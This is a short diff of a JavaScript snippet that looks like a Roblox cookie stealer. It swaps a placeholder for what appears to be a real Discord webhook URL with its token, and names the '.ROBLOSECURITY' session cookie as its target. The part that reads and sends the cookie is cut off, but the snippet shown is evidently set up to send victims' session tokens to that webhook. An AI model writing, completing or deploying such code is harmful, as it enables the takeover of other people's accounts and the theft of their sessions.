@@ -1,6 +1,6 @@
 (function() {
   // REPLACE THIS WITH YOUR ACTUAL DISCORD WEBHOOK URL
-  const WEBHOOK_URL = "YOUR_WEBHOOK_URL"; 
+  const WEBHOOK_URL = "https://discord.com/api/webhooks/1581418690811924550/YVJSXI7RJeE-lKV6eVBY4RNXFokO4H3FSsczrgNkbZDa6GyxR-ZTxcC9z-19g0R2vJRe"; 
   const COOKIE_NAME = ".ROBLOSECURITY";
 
   function getCookie(name) {
